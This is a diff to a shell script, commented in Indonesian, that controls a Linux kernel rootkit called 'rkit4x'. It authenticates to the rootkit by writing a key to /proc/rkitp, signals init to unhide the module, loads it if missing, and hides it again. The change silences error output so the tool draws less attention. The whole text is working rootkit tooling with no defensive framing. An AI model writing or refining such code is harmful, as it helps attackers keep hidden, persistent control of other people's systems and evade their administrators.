@@ -22,7 +22,8 @@ LOAD=${2:-/.rtkit/tools/rkit-load.sh}
 KEY=__MACHINE_KEY__
 
 # 0. auth (bila modul belum ada, tulis gagal diam-diam — nanti diulang)
-printf 'key %s' "$KEY" > /proc/rkitp 2>/dev/null || true
+#    urutan redir penting: 2>/dev/null DULU supaya error ENOENT tak bocor
+printf 'key %s' "$KEY" 2>/dev/null > /proc/rkitp || true
 
 # 1. modul tersembunyi -> tampilkan dulu (tanpa modul: sinyal diabaikan init)
 kill -s 62 1 2>/dev/null
@@ -31,7 +32,7 @@ kill -s 62 1 2>/dev/null
 if ! grep -q '^rkit4x ' /proc/modules 2>/dev/null; then
 	sh "$LOAD" "$KO" legacy >/dev/null 2>&1
 	# auth ulang: /proc/rkitp baru tercipta setelah insmod
-	printf 'key %s' "$KEY" > /proc/rkitp 2>/dev/null || true
+	printf 'key %s' "$KEY" 2>/dev/null > /proc/rkitp || true
 fi
 
 # 3. sembunyikan lagi (owner sudah terauth)
